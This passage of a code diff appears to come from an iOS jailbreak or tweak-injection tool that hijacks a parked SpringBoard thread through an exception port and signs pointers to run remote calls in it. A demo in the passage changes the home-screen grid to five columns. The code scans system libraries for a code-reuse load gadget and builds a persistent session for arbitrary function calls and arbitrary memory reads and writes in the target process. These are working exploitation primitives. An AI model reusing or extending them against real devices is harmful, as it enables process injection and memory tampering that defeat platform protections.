+        if (!RCDuoRemoteMessageTargetSelector(signer, targetThread,
+                targetOriginalOptions, exceptionPort, pending, pendingActive,
+                objcMsgSend, listView, s->iconListModel, 0, 0,0,0,0, &model,
+                logger, error,
+                [tag stringByAppendingString:@":iconListModel"])) return NO;
+    }
+    if (model) {
+        uint64_t grid = 0;
+        if (!RCDuoRemoteMessageTargetSelector(signer, targetThread,
+                targetOriginalOptions, exceptionPort, pending, pendingActive,
+                objcMsgSend, model, s->gridSize, 0, 0,0,0,0, &grid, logger,
+                error, [tag stringByAppendingString:@":gridSize"])) return NO;
+        uint64_t newGrid = (grid & UINT64_C(0xffff0000)) |
+            (columns & UINT64_C(0xffff));
+        if (!RCDuoRemoteMessageTargetSelector(signer, targetThread,
+                targetOriginalOptions, exceptionPort, pending, pendingActive,
+                objcMsgSend, model, s->setGridSize, 1, newGrid,0,0,0, NULL,
+                logger, error,
+                [tag stringByAppendingString:@":setGridSize"])) return NO;
+        RCLog(logger, @"RC DUO FIVE_ICON %@ grid=0x%llx -> 0x%llx",
+              tag, grid, newGrid);
+    }
+    uint64_t layout = 0;
+    if (RCDuoRemoteMessageTargetSelector(signer, targetThread,
+            targetOriginalOptions, exceptionPort, pending, pendingActive,
+            objcMsgSend, listView, s->layout, 0, 0,0,0,0, &layout, logger,
+            error, [tag stringByAppendingString:@":layout"]) && layout) {
+        uint64_t cfg = 0;
+        if (RCDuoRemoteMessageTargetSelector(signer, targetThread,
+                targetOriginalOptions, exceptionPort, pending, pendingActive,
+                objcMsgSend, layout, s->layoutConfiguration, 0, 0,0,0,0,
+                &cfg, logger, error,
+                [tag stringByAppendingString:@":layoutConfiguration"]) &&
+            cfg) {
+            if (!RCDuoRemoteMessageTargetSelector(signer, targetThread,
+                    targetOriginalOptions, exceptionPort, pending, pendingActive,
+                    objcMsgSend, cfg, s->setPortraitColumns, 1, columns,0,0,0,
+                    NULL, logger, error,
+                    [tag stringByAppendingString:@":setNumberOfPortraitColumns"]))
+                return NO;
+        }
+    }
+    if (s->setNeedsLayout &&
+        !RCDuoRemoteMessageTargetSelector(signer, targetThread,
+            targetOriginalOptions, exceptionPort, pending, pendingActive,
+            objcMsgSend, listView, s->setNeedsLayout, 0, 0,0,0,0, NULL,
+            logger, error, [tag stringByAppendingString:@":setNeedsLayout"]))
+        return NO;
+    return YES;
+}
+
+static BOOL RCDuoFiveIconCheckin(
+    RCDuoPACSigner *signer, uint64_t targetThread,
+    uint64_t targetOriginalOptions, mach_port_t exceptionPort,
+    RCDuoExceptionMessage *pending, BOOL *pendingActive,
+    uint64_t difftimeFn, uint64_t runLoopFn, uint64_t runLoopMode,
+    krw_log_block_t logger, NSError **error, NSString *label) {
+    /* Let SpringBoard's main run loop service the watchdog check-in between
+     * remote-call groups; without this the target main thread stays parked
+     * long enough for the WATCHDOG to kill and respring SpringBoard. */
+    return RCDuoRemotePhasePause(signer, targetThread, targetOriginalOptions,
+        exceptionPort, pending, pendingActive, 4, difftimeFn, runLoopFn,
+        runLoopMode, logger, error, label);
+}
+
+static BOOL RCDuoRunFiveIconDemo(
+    RCDuoPACSigner *signer, uint64_t targetThread,
+    uint64_t targetOriginalOptions, mach_port_t exceptionPort,
+    RCDuoExceptionMessage *pending, BOOL *pendingActive,
+    krw_log_block_t logger, NSError **error) {
+    uint64_t objcMsgSend = (uint64_t)(uintptr_t)dlsym(RTLD_DEFAULT,
+                                                      "objc_msgSend");
+    uint64_t mallocFn = (uint64_t)(uintptr_t)dlsym(RTLD_DEFAULT, "malloc");
+    uint64_t setjmpFn = (uint64_t)(uintptr_t)dlsym(RTLD_DEFAULT, "setjmp");
+    if (!setjmpFn) setjmpFn = (uint64_t)(uintptr_t)dlsym(RTLD_DEFAULT,
+                                                          "_setjmp");
+    uint64_t difftimeFn = (uint64_t)(uintptr_t)dlsym(RTLD_DEFAULT,
+                                                     "difftime");
+    uint64_t runLoopFn = (uint64_t)(uintptr_t)dlsym(
+        RTLD_DEFAULT, "CFRunLoopRunInMode");
+    uint64_t objcGetClassFn = (uint64_t)(uintptr_t)dlsym(RTLD_DEFAULT,
+                                                         "objc_getClass");
+    uint64_t selRegisterNameFn = (uint64_t)(uintptr_t)dlsym(RTLD_DEFAULT,
+                                                           "sel_registerName");
+    void *runLoopModeSymbol = dlsym(RTLD_DEFAULT, "kCFRunLoopDefaultMode");
+    uint64_t runLoopMode = runLoopModeSymbol ?
+        *(uint64_t *)runLoopModeSymbol : 0;
+    if (!objcMsgSend || !mallocFn || !setjmpFn || !difftimeFn ||
+        !runLoopFn || !objcGetClassFn || !selRegisterNameFn ||
+        !runLoopMode) {
+        if (error) *error = RCError(171,
+            @"five-icon call targets were unavailable");
+        return NO;
+    }
+    if (!RCDuoTranslateSharedCacheAddress(
+            signer, runLoopMode, NO, &runLoopMode, error,
+            @"kCFRunLoopDefaultMode")) return NO;
+
+    enum {
+        FIVE_STR_SBICONCONTROLLER = 0,
+        FIVE_STR_NSSTRING,
+        FIVE_STR_ROOT_LOCATION,
+        FIVE_SEL_SHARED_INSTANCE,
+        FIVE_SEL_ICON_MANAGER,
+        FIVE_SEL_DOCK_LIST_VIEW,
+        FIVE_SEL_ROOT_FOLDER,
+        FIVE_SEL_LIST_COUNT,
+        FIVE_SEL_LIST_AT_INDEX,
+        FIVE_SEL_MODEL,
+        FIVE_SEL_ICON_LIST_MODEL,
+        FIVE_SEL_GRID_SIZE,
+        FIVE_SEL_SET_GRID_SIZE,
+        FIVE_SEL_LAYOUT,
+        FIVE_SEL_LAYOUT_CONFIGURATION,
+        FIVE_SEL_SET_PORTRAIT_COLUMNS,
+        FIVE_SEL_SET_NEEDS_LAYOUT,
+        FIVE_SEL_LIST_LAYOUT_PROVIDER,
+        FIVE_SEL_LAYOUT_FOR_ICON_LOCATION,
+        FIVE_SEL_STRING_WITH_UTF8,
+        FIVE_NAME_COUNT,
+    };
+    static const char *names[] = {
+        "SBIconController",
+        "NSString",
+        "SBIconLocationRoot",
+        "sharedInstance",
+        "iconManager",
+        "dockListView",
+        "rootFolderController",
+        "iconListViewCount",
+        "iconListViewAtIndex:",
+        "model",
+        "iconListModel",
+        "gridSize",
+        "setGridSize:",
+        "layout",
+        "layoutConfiguration",
+        "setNumberOfPortraitColumns:",
+        "setNeedsLayout",
+        "listLayoutProvider",
+        "layoutForIconLocation:",
+        "stringWithUTF8String:",
+    };
+    _Static_assert(sizeof(names) / sizeof(names[0]) == FIVE_NAME_COUNT,
+                   "five-icon name table mismatch");
+    char table[0x400] = {0};
+    size_t offsets[FIVE_NAME_COUNT] = {0};
+    size_t length = 0;
+    for (int i = 0; i < FIVE_NAME_COUNT; ++i) {
+        size_t n = strlen(names[i]) + 1;
+        if (length + n > sizeof(table)) {
+            if (error) *error = RCError(172, @"five-icon name table full");
+            return NO;
+        }
+        offsets[i] = length;
+        memcpy(table + length, names[i], n);
+        length += n;
+    }
+
+    uint64_t arguments[8] = {0};
+    uint64_t result = 0;
+    arguments[0] = sizeof(table);
+    if (!RCDuoRemoteDispatch(signer, targetThread, targetOriginalOptions,
+            exceptionPort, pending, pendingActive, mallocFn, arguments, 1,
+            NULL, 0, &result, logger, error, @"five-icon-malloc")) return NO;
+    uint64_t buffer = result;
+    if (!buffer) {
+        if (error) *error = RCError(173, @"five-icon target malloc failed");
+        return NO;
+    }
+    if (!RCDuoWriteTargetTable(signer, targetThread, targetOriginalOptions,
+            exceptionPort, pending, pendingActive, buffer, table, length,
+            setjmpFn, logger, error)) return NO;
+
+    uint64_t sbClass = 0, nsClass = 0;
+    arguments[0] = buffer + offsets[FIVE_STR_SBICONCONTROLLER];
+    if (!RCDuoRemoteDispatch(signer, targetThread, targetOriginalOptions,
+            exceptionPort, pending, pendingActive, objcGetClassFn, arguments,
+            1, NULL, 0, &sbClass, logger, error, @"five-icon-class-SB"))
+        return NO;
+    nsClass = RCDuoClass(signer, "NSString");
+    if (!nsClass) {
+        arguments[0] = buffer + offsets[FIVE_STR_NSSTRING];
+        if (!RCDuoRemoteDispatch(signer, targetThread, targetOriginalOptions,
+                exceptionPort, pending, pendingActive, objcGetClassFn,
+                arguments, 1, NULL, 0, &nsClass, logger, error,
+                @"five-icon-class-NSString")) return NO;
+    }
+    if (!sbClass || !nsClass) {
+        if (error) *error = RCError(174,
+            @"five-icon class resolution failed");
+        return NO;
+    }
+
+    uint64_t selectors[FIVE_NAME_COUNT] = {0};
+    int targetSelectorCount = 0;
+    for (int i = FIVE_SEL_SHARED_INSTANCE; i < FIVE_NAME_COUNT; ++i) {
+        uint64_t localSelector = RCDuoSelector(signer, names[i]);
+        if (localSelector) {
+            selectors[i] = localSelector;
+            continue;
+        }
+        arguments[0] = buffer + offsets[i];
+        if (!RCDuoRemoteDispatch(signer, targetThread, targetOriginalOptions,
+                exceptionPort, pending, pendingActive, selRegisterNameFn,
+                arguments, 1, NULL, 0, &result, logger, error,
+                [NSString stringWithFormat:@"five-icon-sel-%d", i])) return NO;
+        if (!result) {
+            if (error) *error = RCError(175,
+                [NSString stringWithFormat:@"five-icon selector %s failed",
+                    names[i]]);
+            return NO;
+        }
+        selectors[i] = result;
+        if (++targetSelectorCount % 4 == 0 &&
+            !RCDuoFiveIconCheckin(signer, targetThread,
+                targetOriginalOptions, exceptionPort, pending, pendingActive,
+                difftimeFn, runLoopFn, runLoopMode, logger, error,
+                [NSString stringWithFormat:@"five-icon-checkin-sel-%d", i]))
+            return NO;
+    }
+    if (!RCDuoFiveIconCheckin(signer, targetThread, targetOriginalOptions,
+            exceptionPort, pending, pendingActive, difftimeFn, runLoopFn,
+            runLoopMode, logger, error, @"five-icon-checkin-selectors"))
+        return NO;
+    RCDuoFiveIconSels sels = {
+        .model = selectors[FIVE_SEL_MODEL],
+        .iconListModel = selectors[FIVE_SEL_ICON_LIST_MODEL],
+        .gridSize = selectors[FIVE_SEL_GRID_SIZE],
+        .setGridSize = selectors[FIVE_SEL_SET_GRID_SIZE],
+        .layout = selectors[FIVE_SEL_LAYOUT],
+        .layoutConfiguration = selectors[FIVE_SEL_LAYOUT_CONFIGURATION],
+        .setPortraitColumns = selectors[FIVE_SEL_SET_PORTRAIT_COLUMNS],
+        .setNeedsLayout = selectors[FIVE_SEL_SET_NEEDS_LAYOUT],
+    };
+
+    uint64_t ctrl = 0, mgr = 0, dock = 0, provider = 0, nsRoot = 0;
+    uint64_t homeLayout = 0, homeCfg = 0, root = 0, count = 0;
+    if (!RCDuoRemoteMessageTargetSelector(signer, targetThread,
+            targetOriginalOptions, exceptionPort, pending, pendingActive,
+            objcMsgSend, sbClass, selectors[FIVE_SEL_SHARED_INSTANCE], 0,
+            0,0,0,0, &ctrl, logger, error, @"five-icon:sharedInstance"))
+        return NO;
+    if (!ctrl) {
+        if (error) *error = RCError(176, @"SBIconController sharedInstance nil");
+        return NO;
+    }
+    if (!RCDuoRemoteMessageTargetSelector(signer, targetThread,
+            targetOriginalOptions, exceptionPort, pending, pendingActive,
+            objcMsgSend, ctrl, selectors[FIVE_SEL_ICON_MANAGER], 0,
+            0,0,0,0, &mgr, logger, error, @"five-icon:iconManager"))
+        return NO;
+    if (!mgr) {
+        if (error) *error = RCError(177, @"SBIconController iconManager nil");
+        return NO;
+    }
+
+    // Home layout provider: SBIconLocationRoot layout configuration.
+    if (RCDuoRemoteMessageTargetSelector(signer, targetThread,
+            targetOriginalOptions, exceptionPort, pending, pendingActive,
+            objcMsgSend, mgr, selectors[FIVE_SEL_LIST_LAYOUT_PROVIDER], 0,
+            0,0,0,0, &provider, logger, error,
+            @"five-icon:listLayoutProvider") && provider) {
+        if (RCDuoRemoteMessageTargetSelector(signer, targetThread,
+                targetOriginalOptions, exceptionPort, pending, pendingActive,
+                objcMsgSend, nsClass, selectors[FIVE_SEL_STRING_WITH_UTF8], 1,
+                buffer + offsets[FIVE_STR_ROOT_LOCATION],0,0,0, &nsRoot,
+                logger, error, @"five-icon:stringWithUTF8String") && nsRoot) {
+            if (RCDuoRemoteMessageTargetSelector(signer, targetThread,
+                    targetOriginalOptions, exceptionPort, pending, pendingActive,
+                    objcMsgSend, provider,
+                    selectors[FIVE_SEL_LAYOUT_FOR_ICON_LOCATION], 1, nsRoot,0,0,0,
+                    &homeLayout, logger, error,
+                    @"five-icon:layoutForIconLocation") && homeLayout) {
+                if (RCDuoRemoteMessageTargetSelector(signer, targetThread,
+                        targetOriginalOptions, exceptionPort, pending,
+                        pendingActive, objcMsgSend, homeLayout,
+                        selectors[FIVE_SEL_LAYOUT_CONFIGURATION], 0, 0,0,0,0,
+                        &homeCfg, logger, error,
+                        @"five-icon:homeLayoutConfiguration") && homeCfg) {
+                    if (!RCDuoRemoteMessageTargetSelector(signer, targetThread,
+                            targetOriginalOptions, exceptionPort, pending,
+                            pendingActive, objcMsgSend, homeCfg,
+                            selectors[FIVE_SEL_SET_PORTRAIT_COLUMNS], 1, 5,
+                            0,0,0, NULL, logger, error,
+                            @"five-icon:homePortraitColumns")) return NO;
+                }
+            }
+        }
+    }
+
+    if (!RCDuoFiveIconCheckin(signer, targetThread, targetOriginalOptions,
+            exceptionPort, pending, pendingActive, difftimeFn, runLoopFn,
+            runLoopMode, logger, error, @"five-icon-checkin-provider"))
+        return NO;
+
+    // Every home-screen page model gets five columns.
+    if (!RCDuoRemoteMessageTargetSelector(signer, targetThread,
+            targetOriginalOptions, exceptionPort, pending, pendingActive,
+            objcMsgSend, mgr, selectors[FIVE_SEL_ROOT_FOLDER], 0, 0,0,0,0,
+            &root, logger, error, @"five-icon:rootFolderController"))
+        return NO;
+    if (root) {
+        if (!RCDuoRemoteMessageTargetSelector(signer, targetThread,
+                targetOriginalOptions, exceptionPort, pending, pendingActive,
+                objcMsgSend, root, selectors[FIVE_SEL_LIST_COUNT], 0, 0,0,0,0,
+                &count, logger, error, @"five-icon:iconListViewCount"))
+            return NO;
+        if (count > 64) count = 64;
+        for (uint64_t page = 0; page < count; ++page) {
+            uint64_t listView = 0;
+            if (!RCDuoRemoteMessageTargetSelector(signer, targetThread,
+                    targetOriginalOptions, exceptionPort, pending, pendingActive,
+                    objcMsgSend, root, selectors[FIVE_SEL_LIST_AT_INDEX], 1,
+                    page,0,0,0, &listView, logger, error,
+                    [NSString stringWithFormat:@"five-icon:page-%llu-list",
+                        page])) return NO;
+            if (!listView) continue;
+            if (!RCDuoPatchIconListView(signer, targetThread,
+                    targetOriginalOptions, exceptionPort, pending, pendingActive,
+                    objcMsgSend, listView, &sels, 5, logger, error,
+                    [NSString stringWithFormat:@"home[%llu]", page])) return NO;
+            if (!RCDuoFiveIconCheckin(signer, targetThread,
+                    targetOriginalOptions, exceptionPort, pending, pendingActive,
+                    difftimeFn, runLoopFn, runLoopMode, logger, error,
+                    [NSString stringWithFormat:@"five-icon-checkin-page-%llu",
+                        page])) return NO;
+        }
+    }
+
+    // Dock list view, if the icon manager exposes one.
+    if (!RCDuoRemoteMessageTargetSelector(signer, targetThread,
+            targetOriginalOptions, exceptionPort, pending, pendingActive,
+            objcMsgSend, mgr, selectors[FIVE_SEL_DOCK_LIST_VIEW], 0, 0,0,0,0,
+            &dock, logger, error, @"five-icon:dockListView")) return NO;
+    if (!dock) {
+        if (!RCDuoRemoteMessageTargetSelector(signer, targetThread,
+                targetOriginalOptions, exceptionPort, pending, pendingActive,
+                objcMsgSend, ctrl, selectors[FIVE_SEL_DOCK_LIST_VIEW], 0,
+                0,0,0,0, &dock, logger, error,
+                @"five-icon:controllerDockListView")) return NO;
+    }
+    if (dock) {
+        if (!RCDuoPatchIconListView(signer, targetThread,
+                targetOriginalOptions, exceptionPort, pending, pendingActive,
+                objcMsgSend, dock, &sels, 5, logger, error, @"dock"))
+            return NO;
+    }
+    if (!RCDuoFiveIconCheckin(signer, targetThread, targetOriginalOptions,
+            exceptionPort, pending, pendingActive, difftimeFn, runLoopFn,
+            runLoopMode, logger, error, @"five-icon-checkin-dock"))
+        return NO;
+
+    if (!RCDuoRemotePhasePause(signer, targetThread, targetOriginalOptions,
+            exceptionPort, pending, pendingActive, 2, difftimeFn, runLoopFn,
+            runLoopMode, logger, error, @"five-icon")) return NO;
+    RCLog(logger,
+          @"RC DUO FIVE_ICON PASS homePages=%llu dock=0x%016llx columns=5",
+          count, dock);
+    return YES;
+}
+
+// Find a tiny shared-cache load gadget that returns a qword from a target
+// address. The app and SpringBoard run the same dyld shared cache; the Duo
+// dispatcher translates the local shared-cache address into the target slide.
+// This is the read half of the new target-side memory carrier. No kernel
+// VM-map read is used here.
+static uint64_t RCDuoFindTargetLoadGadget(uint8_t *argumentRegister,
+                                           uint64_t *localAddress,
+                                           NSError **error) {
+    static uint64_t cached = 0;
+    static uint8_t cachedArg = 0;
+    if (cached && localAddress && argumentRegister) {
+        *localAddress = cached;
+        *argumentRegister = cachedArg;
+        return cached;
+    }
+    uint32_t imageCount = _dyld_image_count();
+    for (uint32_t i = 0; i < imageCount; ++i) {
+        const char *name = _dyld_get_image_name(i);
+        if (!name ||
+            (!strstr(name, "/usr/lib/") && !strstr(name, "/System/Library/"))) {
+            continue;
+        }
+        const struct mach_header_64 *hdr =
+            (const struct mach_header_64 *)_dyld_get_image_header(i);
+        if (!hdr || hdr->magic != MH_MAGIC_64) continue;
+        intptr_t slide = _dyld_get_image_vmaddr_slide(i);
+        const struct load_command *cmd =
+            (const struct load_command *)((const uint8_t *)hdr + sizeof(*hdr));
+        for (uint32_t c = 0; c < hdr->ncmds; ++c) {
+            if (cmd->cmd != LC_SEGMENT_64) {
+                if (!cmd->cmdsize) break;
+                cmd = (const struct load_command *)((const uint8_t *)cmd +
+                                                    cmd->cmdsize);
+                continue;
+            }
+            const struct segment_command_64 *seg =
+                (const struct segment_command_64 *)cmd;
+            if (!(seg->initprot & VM_PROT_EXECUTE) || seg->filesize < 8) {
+                if (!cmd->cmdsize) break;
+                cmd = (const struct load_command *)((const uint8_t *)cmd +
+                                                    cmd->cmdsize);
+                continue;
+            }
+            const uint8_t *base =
+                (const uint8_t *)(uintptr_t)(slide + seg->vmaddr);
+            uint64_t bytes = seg->filesize;
+            for (uint64_t off = 0; off + 8 <= bytes; off += 4) {
+                uint32_t second = 0;
+                memcpy(&second, base + off + 4, sizeof(second));
+                if (second != UINT32_C(0xD65F03C0)) continue; /* ret */
+                uint32_t first = 0;
+                memcpy(&first, base + off, sizeof(first));
+                for (uint8_t n = 0; n < 8; ++n) {
+                    if (first != (UINT32_C(0xF9400000) | ((uint32_t)n << 5)))
+                        continue;
+                    uint64_t gadget = (uint64_t)(uintptr_t)(base + off);
+                    if (localAddress) *localAddress = gadget;
+                    if (argumentRegister) *argumentRegister = n;
+                    cached = gadget;
+                    cachedArg = n;
+                    return gadget;
+                }
+            }
+            if (!cmd->cmdsize) break;
+            cmd = (const struct load_command *)((const uint8_t *)cmd +
+                                                cmd->cmdsize);
+        }
+    }
+    if (error) *error = RCError(182,
+        @"no shared-cache load gadget (ldr x0,[xN]; ret) was found");
+    return 0;
+}
+
+// Probe target-side memory access from inside a Duo target session. The
+// target mallocs and memsets its own buffer; the app reads it back through the
+// load gadget. This validates the carrier the static-tweak r_* layer needs,
+// without any kernel VM-map/page-mapping operation.
+static BOOL RCDuoRunMemoryProbe(
+    RCDuoPACSigner *signer, uint64_t targetThread,
+    uint64_t targetOriginalOptions, mach_port_t exceptionPort,
+    RCDuoExceptionMessage *pending, BOOL *pendingActive,
+    krw_log_block_t logger, NSError **error) {
+    uint64_t mallocFn = (uint64_t)(uintptr_t)dlsym(RTLD_DEFAULT, "malloc");
+    uint64_t memsetFn = (uint64_t)(uintptr_t)dlsym(RTLD_DEFAULT, "memset");
+    if (!mallocFn || !memsetFn) {
+        if (error) *error = RCError(177,
+            @"memory-probe target malloc/memset was unavailable");
+        return NO;
+    }
+
+    uint8_t gadgetArg = 0;
+    uint64_t gadget = RCDuoFindTargetLoadGadget(&gadgetArg, NULL, error);
+    if (!gadget) return NO;
+    RCLog(logger, @"RC DUO LOAD_GADGET local=0x%016llx arg=x%u",
+          gadget, (unsigned)gadgetArg);
+
+    uint64_t arguments[8] = {0x40, 0, 0, 0, 0, 0, 0, 0};
+    uint64_t targetBuffer = 0;
+    if (!RCDuoRemoteDispatch(signer, targetThread, targetOriginalOptions,
+            exceptionPort, pending, pendingActive, mallocFn, arguments, 1,
+            NULL, 0, &targetBuffer, logger, error,
+            @"memory-probe:target-malloc")) {
+        return NO;
+    }
+    if (!targetBuffer) {
+        if (error) *error = RCError(178,
+            @"memory-probe target malloc returned NULL");
+        return NO;
+    }
+    RCLog(logger, @"RC DUO MEMORY_PROBE targetBuffer=0x%016llx",
+          targetBuffer);
+
+    uint64_t fillArgs[8] = {targetBuffer, 0x5a, 0x40, 0, 0, 0, 0, 0};
+    uint64_t fillResult = 0;
+    if (!RCDuoRemoteDispatch(signer, targetThread, targetOriginalOptions,
+            exceptionPort, pending, pendingActive, memsetFn, fillArgs, 3,
+            NULL, 0, &fillResult, logger, error,
+            @"memory-probe:target-memset")) {
+        return NO;
+    }
+
+    uint64_t readArgs[8] = {0, 0, 0, 0, 0, 0, 0, 0};
+    readArgs[gadgetArg] = targetBuffer;
+    uint64_t firstQword = 0;
+    if (!RCDuoRemoteDispatch(signer, targetThread, targetOriginalOptions,
+            exceptionPort, pending, pendingActive, gadget, readArgs, 8,
+            NULL, 0, &firstQword, logger, error,
+            @"memory-probe:gadget-read0")) {
+        return NO;
+    }
+    uint64_t expected = UINT64_C(0x5a5a5a5a5a5a5a5a);
+    RCLog(logger,
+          @"RC DUO MEMORY_PROBE target=0x%016llx read0=0x%016llx expected=0x%016llx",
+          targetBuffer, firstQword, expected);
+    if (firstQword != expected) {
+        if (error) *error = RCError(183,
+            @"memory-probe load gadget read the wrong value");
+        return NO;
+    }
+
+    uint64_t fillArgs2[8] = {targetBuffer, 0xa5, 0x40, 0, 0, 0, 0, 0};
+    if (!RCDuoRemoteDispatch(signer, targetThread, targetOriginalOptions,
+            exceptionPort, pending, pendingActive, memsetFn, fillArgs2, 3,
+            NULL, 0, &fillResult, logger, error,
+            @"memory-probe:target-memset2")) {
+        return NO;
+    }
+    readArgs[gadgetArg] = targetBuffer + 0x38;
+    uint64_t lastQword = 0;
+    if (!RCDuoRemoteDispatch(signer, targetThread, targetOriginalOptions,
+            exceptionPort, pending, pendingActive, gadget, readArgs, 8,
+            NULL, 0, &lastQword, logger, error,
+            @"memory-probe:gadget-read1")) {
+        return NO;
+    }
+    if (lastQword != UINT64_C(0xa5a5a5a5a5a5a5a5)) {
+        if (error) *error = RCError(184,
+            @"memory-probe second write/readback did not persist");
+        return NO;
+    }
+    RCLog(logger,
+          @"RC DUO MEMORY_PROBE PASS target=0x%016llx gadgetArg=x%u first=0x%016llx last=0x%016llx",
+          targetBuffer, (unsigned)gadgetArg, firstQword, lastQword);
+    return YES;
+}
+
+// ---------------------------------------------------------------------------
+// Persistent general Duo session
+//
+// The app-side static tweaks run synchronously on their own thread. The Duo
+// target state (signer, parked target thread, exception port, pending return
+// trap) lives on this session thread instead. The session thread waits on a
+// condition for target calls and memory commands, executes them against the
+// parked target, and returns results to the app-side caller. Nothing in the
+// legacy kernel VM-map path is used here.
+// ---------------------------------------------------------------------------
+
+typedef enum {
+    RCDuoGeneralCommandNone = 0,
+    RCDuoGeneralCommandCallName,
+    RCDuoGeneralCommandCallAddress,
+    RCDuoGeneralCommandRead,
+    RCDuoGeneralCommandWrite,
+} RCDuoGeneralCommandKind;
+
+typedef struct {
+    pthread_mutex_t apiMutex;
+    pthread_mutex_t mutex;
+    pthread_cond_t cond;
+    BOOL initialized;
+    BOOL threadStarted;
+    BOOL everReady;
+    BOOL ready;
+    BOOL failed;
+    BOOL active;
+    BOOL stop;
+    BOOL commandPending;
+    BOOL commandDone;
+    BOOL commandOK;
+    RCDuoGeneralCommandKind commandKind;
+    char name[256];
+    uint64_t address;
+    uint64_t args[8];
+    uint64_t targetAddress;
+    void *buffer;
+    size_t size;
+    uint64_t result;
+    int errorCode;
+    char errorMessage[512];
+    pid_t targetPID;
+    uint64_t generation;
+    pthread_t thread;
+} RCDuoGeneralSessionState;
+
+static RCDuoGeneralSessionState gRCDuoGeneral;
+static pthread_once_t gRCDuoGeneralInitOnce = PTHREAD_ONCE_INIT;
+static __strong krw_log_block_t gRCDuoGeneralLogger;
+static _Atomic uint64_t gRCDuoGeneralGeneration = 0;
+
+static void RCDuoGeneralInitOnce(void) {
+    pthread_mutex_init(&gRCDuoGeneral.apiMutex, NULL);
+    pthread_mutex_init(&gRCDuoGeneral.mutex, NULL);
+    pthread_cond_init(&gRCDuoGeneral.cond, NULL);
+    gRCDuoGeneral.initialized = YES;
+}
+
+static void RCDuoGeneralStoreErrorLocked(int code, NSError *error) {
+    gRCDuoGeneral.errorCode = code ?: 199;
+    const char *message = error.localizedDescription.UTF8String;
+    snprintf(gRCDuoGeneral.errorMessage, sizeof(gRCDuoGeneral.errorMessage),
+             "%s", message ?: "Duo general session failed");
+}
+
+static BOOL RCDuoGeneralReadTarget(
+    RCDuoPACSigner *signer, uint64_t targetThread,
+    uint64_t targetOriginalOptions, mach_port_t exceptionPort,
+    RCDuoExceptionMessage *pending, BOOL *pendingActive,
+    uint64_t gadget, uint8_t gadgetArg,
+    uint64_t address, void *buffer, size_t size,
+    krw_log_block_t logger, NSError **error) {
+    if (!size) return YES;
+    uint8_t *dst = (uint8_t *)buffer;
+    size_t offset = 0;
+    while (offset < size) {
+        uint64_t current = address + (uint64_t)offset;
+        uint64_t aligned = current & ~UINT64_C(7);
+        uint64_t value = 0;
+        uint64_t args[8] = {0, 0, 0, 0, 0, 0, 0, 0};
+        args[gadgetArg] = aligned;
+        if (!RCDuoRemoteDispatch(signer, targetThread, targetOriginalOptions,
+                exceptionPort, pending, pendingActive, gadget, args, 8,
+                NULL, 0, &value, logger, error,
+                @"general-session:read")) {
+            return NO;
+        }
+        uint8_t bytes[8];
+        memcpy(bytes, &value, sizeof(bytes));
+        size_t base = (size_t)(current - aligned);
+        size_t count = size - offset;
+        if (count > sizeof(bytes) - base) count = sizeof(bytes) - base;
+        memcpy(dst + offset, bytes + base, count);
+        offset += count;
+    }
+    return YES;
+}
+
+static BOOL RCDuoGeneralWriteTarget(
+    RCDuoPACSigner *signer, uint64_t targetThread,
+    uint64_t targetOriginalOptions, mach_port_t exceptionPort,
+    RCDuoExceptionMessage *pending, BOOL *pendingActive,
+    uint64_t scratch, uint64_t setjmpFn, uint64_t memcpyFn,
+    uint64_t address, const void *buffer, size_t size,
+    krw_log_block_t logger, NSError **error) {
+    const uint8_t *src = (const uint8_t *)buffer;
+    size_t offset = 0;
+    while (offset < size) {
+        size_t count = size - offset;
+        if (count > 80) count = 80;
+        if (!RCDuoWriteTargetTable(signer, targetThread,
+                targetOriginalOptions, exceptionPort, pending, pendingActive,
+                scratch, src + offset, count, setjmpFn, logger, error)) {
+            return NO;
+        }
+        uint64_t args[8] = {address + (uint64_t)offset, scratch,
+                            (uint64_t)count, 0, 0, 0, 0, 0};
+        uint64_t result = 0;
+        if (!RCDuoRemoteDispatch(signer, targetThread,
+                targetOriginalOptions, exceptionPort, pending, pendingActive,
+                memcpyFn, args, 3, NULL, 0, &result, logger, error,
+                @"general-session:write-memcpy")) {
+            return NO;
+        }
+        offset += count;
+    }
+    return YES;
+}
+
+static BOOL RCDuoGeneralSessionLoop(
+    RCDuoPACSigner *signer, uint64_t targetThread,
+    uint64_t targetOriginalOptions, mach_port_t exceptionPort,
+    RCDuoExceptionMessage *pending, BOOL *pendingActive,
+    pid_t targetPID, krw_log_block_t logger, NSError **error) {
+    uint8_t gadgetArg = 0;
+    uint64_t gadget = RCDuoFindTargetLoadGadget(&gadgetArg, NULL, error);
+    uint64_t mallocFn = (uint64_t)(uintptr_t)dlsym(RTLD_DEFAULT, "malloc");
+    uint64_t memcpyFn = (uint64_t)(uintptr_t)dlsym(RTLD_DEFAULT, "memcpy");
+    uint64_t setjmpFn = (uint64_t)(uintptr_t)dlsym(RTLD_DEFAULT, "setjmp");
+    if (!setjmpFn) setjmpFn = (uint64_t)(uintptr_t)dlsym(RTLD_DEFAULT,
+                                                     "_setjmp");
+    if (!gadget || !mallocFn || !memcpyFn || !setjmpFn) {
+        if (error) *error = RCError(185,
+            @"general-session target memory targets were unavailable");
+        return NO;
+    }
+
+    uint64_t mallocArgs[8] = {0x100, 0, 0, 0, 0, 0, 0, 0};
+    uint64_t scratch = 0;
+    if (!RCDuoRemoteDispatch(signer, targetThread, targetOriginalOptions,
+            exceptionPort, pending, pendingActive, mallocFn, mallocArgs, 1,
+            NULL, 0, &scratch, logger, error,
+            @"general-session:scratch-malloc")) {
+        return NO;
+    }
+    if (!scratch) {
+        if (error) *error = RCError(186,
+            @"general-session target scratch allocation returned NULL");
+        return NO;
+    }
+
+    BOOL workerReadSession = NO;
+    if (gRCDuoWorkerIO && gRCDuoWorkerIO->fd >= 0) {
+        NSError *readSessionError = nil;
+        workerReadSession = RCDuoWorkerIOReadSessionBegin(gRCDuoWorkerIO,
+                                                          &readSessionError);
+        if (!workerReadSession) {
+            RCLog(logger,
+                  @"RC DUO GENERAL_READ_SESSION begun=0 error=%@",
+                  readSessionError.localizedDescription ?: @"unknown");
+        }
+    }
+
+    pthread_mutex_lock(&gRCDuoGeneral.mutex);
+    gRCDuoGeneral.targetPID = targetPID;
+    gRCDuoGeneral.ready = YES;
+    gRCDuoGeneral.everReady = YES;
+    gRCDuoGeneral.active = YES;
+    gRCDuoGeneral.failed = NO;
+    gRCDuoGeneral.stop = NO;
+    gRCDuoGeneral.commandPending = NO;
+    gRCDuoGeneral.commandDone = NO;
+    gRCDuoGeneral.commandOK = NO;
+    gRCDuoGeneral.generation = atomic_fetch_add_explicit(
